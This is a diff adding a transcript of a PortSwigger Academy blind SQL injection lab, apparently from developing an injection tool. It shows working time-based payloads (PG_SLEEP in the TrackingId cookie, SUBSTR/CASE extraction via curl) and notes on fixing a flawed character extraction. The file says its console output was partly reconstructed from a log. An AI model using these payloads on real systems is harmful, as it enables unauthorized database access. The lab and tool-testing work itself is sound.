@@ -1,0 +1,101 @@
+# LAB-27 transcript — PortSwigger Academy "Blind SQL injection with time delays".
+# Injection point: the TrackingId analytics cookie. No results, no error text,
+# no response difference on rows-vs-error. The clock is the only channel, and a
+# single 10-second delay is the whole solve condition.
+#
+# NOTE ON THIS FILE: the console output below was reconstructed from the session
+# log after the working scratchpad path used during the run turned out to be
+# stale (a /tmp path from a different working directory), so the tee'd files were
+# lost. Every [SUCCESS]/[STATS]/timing line reproduced here was copied from the
+# run output as it was read at the time; the shell framing around it is
+# reconstructed. The LAB-28 transcript is a first-hand capture.
+#
+# Code changed for this lab: the engine's threads-vs-time-vector warning
+# (internal/engine/engine.go) and character confirmation on time vectors
+# (internal/extract/confirm.go, internal/extract/extractor.go). Detection itself
+# needed no change.
+
+# ===========================================================================
+# PART 1 — the channel
+# ===========================================================================
+
+# The page does not move. Valid cookie, broken cookie, false condition: same
+# status, same size, same body. There is no boolean oracle and no error surface.
+$ curl -sk -o /dev/null -w 'code=%{http_code} size=%{size_download} t=%{time_total}\n' https://<lab>/ -H "Cookie: TrackingId=abc"
+code=200 size=10925 t=1.09
+$ curl -sk -o /dev/null -w 'code=%{http_code} size=%{size_download} t=%{time_total}\n' https://<lab>/ -H "Cookie: TrackingId=abc'"
+code=200 size=10925 t=1.13
+$ curl -sk -o /dev/null -w 'code=%{http_code} size=%{size_download} t=%{time_total}\n' https://<lab>/ -H "Cookie: TrackingId=abc' AND '1'='2"
+code=200 size=10925 t=1.11
+
+# ===========================================================================
+# PART 2 — the solve
+# ===========================================================================
+
+$ ./sqlex -u "https://<lab>/" --cookie "TrackingId=<value>" -t T -b \
+          --flush-session --time-sec 10 --threads 1
+
+[INFO] testing 'COOKIE' parameter 'TrackingId'
+[SUCCESS] 'TrackingId' is vulnerable
+  Backend  : PostgreSQL
+  Technique: time-based blind
+  Title    : PostgreSQL > 8.1 AND time-based blind (comment)
+  Payload  : ' AND 4564=(SELECT 4564 FROM PG_SLEEP(10))--
+  Evidence : baseline mean=1.41s stddev=0.46s max=1.88s threshold=9.40s; sleep(0) avg 1.09s,
+             sleep(10) 11.61s, sleep(20) 21.13s — delay scales with the injected value
+
+[STATS] 118 requests in 225.1s
+
+# The evidence line is the finding: a modelled baseline (mean + stddev, not a
+# fixed constant), a zero-delay control below the threshold, and two scaling
+# samples that track the number in the payload.
+
+# Lab status after the run:
+$ curl -sk https://<lab>/ | grep -o 'widgetcontainer-lab-status is-[a-z]*'
+widgetcontainer-lab-status is-solved
+$ curl -sk https://<lab>/ | grep -o 'Congratulations, you solved the lab'
+Congratulations, you solved the lab
+
+# ===========================================================================
+# PART 3 — pushing the same vector into extraction, and what broke
+# ===========================================================================
+
+# Defect A: this target serialises sleeping queries. With more than one thread,
+# a request that queues behind a parked PG_SLEEP inherits its wait, and every
+# timing in the batch is contaminated. A 2-second sleep was measured at 54.8s.
+# Hand probes needed ~15s of drain time between them to read stable timings.
+
+# Defect B: --current-db returned 'publtc'. The real value is 'public'.
+# Ground truth, taken by hand with 15s gaps (both delayed => both true):
+$ curl -sk -o /dev/null -w 't=%{time_total}\n' https://<lab>/ \
+   -H "Cookie: TrackingId=x' AND (SELECT CASE WHEN (CURRENT_SCHEMA()::text='public') THEN PG_SLEEP(5) ELSE PG_SLEEP(0) END)::text=''--"
+t=5.61
+$ curl -sk -o /dev/null -w 't=%{time_total}\n' https://<lab>/ \
+   -H "Cookie: TrackingId=x' AND (SELECT CASE WHEN (SUBSTR(CURRENT_SCHEMA()::text,5,1)='i') THEN PG_SLEEP(5) ELSE PG_SLEEP(0) END)::text=''--"
+t=5.58
+
+# So the DBMS answers position 5 = 'i' correctly when asked directly; the binary
+# search got it wrong. One contaminated probe sends the walk into the wrong half
+# of the range and every later probe for that character stays consistent with it,
+# so the output is a plausible character rather than a visible error.
+
+# Fix: internal/extract/confirm.go — after a time-based search concludes the
+# character at position n is c, ask the target directly whether position n
+# equals c. Accept only if that probe delays; otherwise re-run the search (up to
+# 2 attempts) and, failing that, print
+#   [WARNING] character N ('c') could not be confirmed after 3 searches; the value may be wrong
+# One extra request per character, on time vectors only.
+
+# ===========================================================================
+# PART 4 — re-verification blocked
+# ===========================================================================
+
+# Re-running the fixed build against this instance reported "not injectable" at
+# both --time-sec 5 and --time-sec 10. Manual probing showed the sleeps had
+# stopped firing entirely, and shortly after the homepage returned code=000:
+$ curl -sk -o /dev/null -w 'code=%{http_code} t=%{time_total}\n' https://<lab>/
+code=000 t=30.01
+
+# The instance had been torn down, not the tool regressed. The confirmation fix
+# was verified end to end on LAB-28 instead — same time channel, with an actual
+# value to read.
